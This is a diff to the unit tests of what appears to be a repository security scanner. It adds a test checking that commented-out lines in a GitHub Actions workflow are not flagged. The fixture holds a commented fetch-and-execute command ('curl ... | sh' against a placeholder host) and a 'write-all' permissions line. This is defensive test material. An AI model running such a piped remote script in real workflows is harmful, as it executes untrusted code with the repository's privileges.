@@ -385,5 +385,17 @@ class LocalEnvTests(unittest.TestCase):
             self.assertEqual(found, [".env"])
 
 
+class CommentedWorkflowTests(unittest.TestCase):
+    def test_commented_lines_are_not_reported(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            workflows = root / ".github" / "workflows"
+            workflows.mkdir(parents=True)
+            (workflows / "ci.yml").write_text(
+                "on: push\n# permissions: write-all\njobs:\n  a:\n    steps:\n"
+                "      # - run: curl https://example.com/i.sh | sh\n", encoding="utf-8")
+            self.assertEqual(repo_shield.scan(root)["findings"], [])
+
+
 if __name__ == "__main__":
     unittest.main()
